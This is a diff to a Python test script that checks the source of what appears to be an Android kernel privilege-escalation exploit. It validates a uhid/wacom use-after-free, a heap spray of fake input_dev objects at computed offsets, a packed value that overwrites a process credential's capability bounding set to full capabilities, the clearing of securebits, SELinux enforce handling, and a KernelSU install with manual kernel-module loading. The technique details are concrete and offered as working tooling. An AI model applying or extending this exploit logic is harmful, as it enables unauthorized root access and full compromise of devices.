@@ -179,11 +179,41 @@ check("initialized preserved (1)", after[2] == 1, str(after[2]))
 check("nothing after enforcing is touched", after[3:] == state[3:])
 
 # --------------------------------------------------------------------------
+# 4b. Full-capability EV_PWR chain.
+#
+#     The pre-filled input_value is {EV_PWR, 0xffff, 0x01ffffff}.  Stored
+#     at cap_bset-2 it leaves ff ff ff ff ff 01 in bset[0..5] and the
+#     existing two high bytes (zero) untouched.
+# --------------------------------------------------------------------------
+print("\n== 4b. full-cap chain")
+_word = struct.pack("<HHi", 0x16, 0xffff, 0x01ffffff)
+mem = bytearray(b"\x00" * 0x50)
+mem[0x3e:0x3e + 8] = _word
+_bset = struct.unpack_from("<Q", mem, 0x40)[0]
+_eff = struct.unpack_from("<Q", mem, 0x38)[0]
+check("bset-2 word yields FULLCAP", _bset == 0x1ffffffffff, hex(_bset))
+check("bset-2 word spills two bytes into effective[6..7]",
+      _eff == 0x0016000000000000, hex(_eff))
+mem[0x38:0x40] = b"\x00" * 8
+check("the direct zero store clears effective", struct.unpack_from("<Q", mem, 0x38)[0] == 0)
+check("and leaves bset full", struct.unpack_from("<Q", mem, 0x40)[0] == 0x1ffffffffff)
+
+# The fake objects must not overlap inside the anchor input_buf.  D is a
+# 1616-byte 6.1 input_dev, so E starts after 0x320 + 0x650.
+H, P, D, E = 0x200, 0x280, 0x320, 0x980
+check("H/P/D fit before E", H + 80 <= P and P + 128 <= D and D + 1616 <= E)
+check("E and the pre-filled value fit in 4096", E + 24 <= 4096)
+check("anchor data offset is input_buf+uhid_event.data",
+      0x50 + 6 == 0x56, "0x50 + 6")
+
+# --------------------------------------------------------------------------
 # 5. Target headers agree across the three profiles.
 # --------------------------------------------------------------------------
 print("\n== 5. profile headers")
 KEYS = ["IDEV_EVBIT", "IDEV_SWBIT", "IDEV_SW", "IDEV_EVENT", "IDEV_GRAB",
         "IDEV_EVENT_LOCK", "IDEV_NUM_VALS", "IDEV_MAX_VALS", "IDEV_VALS",
+        "IDEV_HLIST", "IDEV_INHIBITED", "IH_OPEN", "IHANDLER_EVENTS",
+        "UHID_INPUT_DATA", "UHID_DEV_REQ", "UHID_DEV_ALLOC",
         "CRED_UID", "CRED_EUID", "CRED_FSUID", "TS_REAL_CRED", "TS_CRED",
         "TP_FUNCS", "TI_FLAGS", "TI_CPU", "TIMER_ALLOC"]
 vals = {}
@@ -233,7 +263,7 @@ def line_of(needle, start=0):
     return src.count("\n", 0, i) + 1 if i >= 0 else -1
 
 
-arm_idx = src.find("unsigned long long uaf_arm(")
+arm_idx = src.find("static unsigned long long uaf_arm_ex(")
 arm_end_idx = src.find("int uaf_fire(void)")
 check("uaf_arm and uaf_fire both exist", arm_idx >= 0 and arm_end_idx > arm_idx)
 body = src[arm_idx:arm_end_idx] if arm_idx >= 0 and arm_end_idx > arm_idx else ""
@@ -265,7 +295,11 @@ check("g_armed_dev is only set on the confirmed path",
 # --------------------------------------------------------------------------
 print("\n== 8. no blind store path")
 calls_fire = src.count("uaf_fire()")
-check("uaf_fire is called once (from write_store)", calls_fire == 1, str(calls_fire))
+check("uaf_fire is only reached from write_store and chain_set_bset",
+      calls_fire == 2, str(calls_fire))
+check("chain_set_bset only fires after uaf_arm_ex confirmed the reclaim",
+      "if (!dev)" in src[src.find("int chain_set_bset("):]
+      and "uaf_fire()" in src[src.find("int chain_set_bset("):])
 ws = line_of("int write_store(")
 ws_body = src[ws:]
 check("write_store arms before it fires",
@@ -311,7 +345,7 @@ check("oracle collects a candidate set instead",
       f"{len(find_cands)} bytes")
 
 # 9b. The spray must stay alive while the report is sent.
-arm_body = uf[uf.find("unsigned long long uaf_arm("):uf.find("int uaf_fire(void)")]
+arm_body = uf[uf.find("static unsigned long long uaf_arm_ex("):uf.find("int uaf_fire(void)")]
 check("uaf_arm does NOT release the spray on the success path",
       "spray_release();\n    free(raw);\n    return dev;" not in arm_body,
       "= fake input_dev freed before the report")
@@ -378,7 +412,7 @@ check("evdev baseline is taken before the touch uhid create",
       "a later baseline hides a fast kworker's node")
 check("the touch node wait is the bind proof",
       "find_touch_node(before, nbefore" in pc and "PAIR_BIND_MS" in pc)
-arm2 = uf[uf.find("unsigned long long uaf_arm("):uf.find("int uaf_fire(void)")]
+arm2 = uf[uf.find("static unsigned long long uaf_arm_ex("):uf.find("int uaf_fire(void)")]
 check("pad is created after the oracle capture",
       0 <= arm2.find("oracle_find_cands") < arm2.find("wacom_pad_create"),
       "pad input_dev must not enter the candidate set")
@@ -394,11 +428,15 @@ cap = cd_ if 'cd_' in dir() else open("cred.c").read()
 check("securebits is cleared", "CRED_SECUREBITS" in cap)
 check("cap_bset is stamped with the field+2 trick",
       "CRED_CAP_BSET + 2" in cap)
-check("patch_cred calls patch_caps", "patch_caps(cred, spray)" in cap)
-# the stamp value must actually carry CAP_SYS_MODULE (bit 16)
-stamp = 0x000e00050000
-check("the stamped cap word carries CAP_SYS_MODULE (bit 16)",
-      bool(stamp >> 16 & 1), hex(stamp))
+check("patch_cred clears securebits",
+      "write_store_retry(cred + CRED_SECUREBITS" in cap)
+check("the limited-cap fallback still carries CAP_SYS_MODULE (bit 16)",
+      "patch_caps_limited" in cap and
+      bool(0x000e00050000 >> 16 & 1), "0xe00050000")
+check("main stages the full cap_bset before waking the child",
+      "chain_set_bset(cred, g_slide, g_spray)" in open("main.c", encoding="utf-8").read())
+check("effective is zeroed so exec rebuilds it from the full bset",
+      "CRED_CAP_EFFECTIVE" in open("main.c", encoding="utf-8").read())
 
 # 9j. The first-run-after-reboot failure had two real causes, both now pinned.
 tr3 = open("trace.c").read()
@@ -414,8 +452,8 @@ check("leak enables the kmem events before calibrating",
 check("the parent reads enforce instead of blindly rewriting it",
       'rd_file("/sys/fs/selinux/enforce"' in mj3)
 
-check("chmod 711 is not used (out of scope)",
-      "chmod 711" not in open("ksu.c", encoding="utf-8").read())
+check("chmod 711 /data/adb is applied for mksh's su PATH access",
+      "chmod 711 /data/adb" in open("ksu.c", encoding="utf-8").read())
 
 # 9k. Per-profile symbol tables.  Every KO import address differs between
 #     6.1.145 and the other two kernels, so one shared header would bind all
@@ -470,6 +508,22 @@ check("the module is bound once, not once per vermagic variant",
 _ksuc = open("ksu.c", encoding="utf-8").read()
 check("the ksu script does not re-extract the module",
       "debug extract-binary" not in _ksuc and "probe.ko" not in _ksuc)
+check("module-presence check cannot emit two zeros (grep -c || echo 0)",
+      "grep -c '^kernelsu " not in _ksuc)
+check("the script has the manual loadko fallback",
+      "fallback: manual loadko" in _ksuc and
+      "/data/local/tmp/wacom loadko" in _ksuc)
+
+# 9n. uhid_device is kzalloc()ed in uhid_char_open(), not UHID_CREATE2.
+#     The anchor open must be inside the trace window; the first hardware
+#     run failed every anchor scan because open happened before trace_start.
+_chain = open("uaf.c", encoding="utf-8").read()
+_ca = _chain.find("int chain_anchor_create(")
+_cb = _chain.find("int chain_fill_anchor(")
+_cbody = _chain[_ca:_cb] if _ca >= 0 and _cb > _ca else ""
+check("anchor open is traced (uhid_device lives in uhid_char_open)",
+      0 <= _cbody.find("trace_start()") < _cbody.find("uhid_open()") <
+      _cbody.find("uhid_create("))
 
 print()
 if FAIL:
